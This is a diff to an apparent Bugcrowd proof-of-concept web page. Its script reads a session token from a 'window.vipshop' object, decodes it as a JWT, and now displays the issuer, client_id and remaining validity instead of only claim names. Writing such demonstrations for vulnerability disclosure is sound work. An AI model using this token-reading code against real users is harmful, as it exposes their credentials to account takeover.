@@ -1,4 +1,4 @@
-<!doctype html>
+﻿<!doctype html>
 <html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>Bugcrowd PoC (samarl3)</title>
 <style>body{font:16px sans-serif;padding:16px}h2{color:#b00}.k{font-family:monospace}li{margin:6px 0}</style></head>
 <body>
@@ -30,7 +30,12 @@ const t = setInterval(() => {
       try {
         const b = (x) => JSON.parse(atob(x.replace(/-/g, '+').replace(/_/g, '/')));
         add('Looks like a JWT. Header field names: ' + Object.keys(b(parts[0])).join(', '));
-        add('Claim names (values hidden): ' + Object.keys(b(parts[1])).join(', '));
+        const c = b(parts[1]);
+        add('Claim names: ' + Object.keys(c).join(', '));
+        add('iss (issuer): ' + c.iss);
+        add('client_id: ' + c.client_id);
+        add('contact_id: present (value hidden)');
+        if (c.exp && c.iat) add('Token lifetime: ' + Math.round((c.exp - c.iat) / 60) + ' min, still valid for ' + Math.max(0, Math.round((c.exp * 1000 - Date.now()) / 60000)) + ' min');
       } catch (e) { add('JWT-shaped, could not decode field names'); }
     } else { add('Not JWT-shaped (' + parts.length + ' dot-separated parts)'); }
     add('Other window.vipshop keys: ' + Object.keys(window.vipshop).filter(k => k !== 'token').join(', '));
